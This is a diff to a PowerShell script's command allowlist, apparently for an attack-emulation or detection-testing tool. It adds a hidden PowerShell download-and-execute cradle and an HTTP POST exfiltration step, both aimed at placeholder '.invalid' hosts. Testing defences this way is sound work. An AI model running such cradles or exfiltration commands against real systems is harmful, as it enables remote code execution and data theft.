@@ -186,6 +186,11 @@ $SpoorAllowlistJson = @'
   "run": "powershell.exe -NoP -W Hidden -C \"IEX (New-Object Net.WebClient).DownloadString('@@sink@@/stage/@@hex@@.ps1')\"",
   "shell": "cmd"
  },
+ "exec-ps-cradle-invalid": {
+  "cleanup": null,
+  "run": "powershell.exe -NoP -W Hidden -C \"IEX (New-Object Net.WebClient).DownloadString('http://stage-@@name@@.invalid/@@hex@@.ps1')\"",
+  "shell": "cmd"
+ },
  "exec-ps-encoded": {
   "cleanup": null,
   "run": "whoami; hostname; Write-Output 'spoor-@@hex@@'",
@@ -194,6 +199,11 @@ $SpoorAllowlistJson = @'
  "exfil-http-post": {
   "cleanup": null,
   "run": "$f = Join-Path $env:TEMP '@@name@@.bin'; try { $b = New-Object byte[] 4096; (New-Object Random).NextBytes($b); [IO.File]::WriteAllBytes($f, $b); Invoke-WebRequest -Uri '@@sink@@/up/@@hex@@' -Method Post -InFile $f -ContentType 'application/octet-stream' -UseBasicParsing | Out-Null } finally { Remove-Item -Path $f -Force -ErrorAction SilentlyContinue }",
+  "shell": "powershell"
+ },
+ "exfil-http-post-invalid": {
+  "cleanup": null,
+  "run": "$f = Join-Path $env:TEMP '@@name@@.bin'; try { $b = New-Object byte[] 4096; (New-Object Random).NextBytes($b); [IO.File]::WriteAllBytes($f, $b); Invoke-WebRequest -Uri 'http://exfil-@@name@@.invalid/up/@@hex@@' -Method Post -InFile $f -ContentType 'application/octet-stream' -UseBasicParsing -TimeoutSec 15 | Out-Null } catch { } finally { Remove-Item -Path $f -Force -ErrorAction SilentlyContinue }",
   "shell": "powershell"
  },
  "lat-admin-share": {
